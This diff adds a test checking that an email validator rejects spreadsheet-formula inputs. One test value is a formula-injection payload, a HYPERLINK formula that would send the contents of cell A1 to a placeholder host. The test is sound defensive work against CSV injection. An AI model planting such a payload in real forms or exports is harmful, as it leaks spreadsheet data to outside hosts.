@@ -250,3 +250,12 @@ describe("number formatting", () => {
     expect(normalizeNumber("1,250.50")).toBe("1250.50");
   });
 });
+
+describe("isEmail refuses formulas", () => {
+  it("an address that a spreadsheet would run is not an address", () => {
+    for (const v of ['=HYPERLINK("http://x?"&A1)@x.com', "+carol@example.com", "-a@example.com", "@a@example.com", "a(b)@example.com"]) {
+      expect(isEmail(v), v).toBe(false);
+    }
+    expect(isEmail("carol+news@example.com")).toBe(true);
+  });
+});
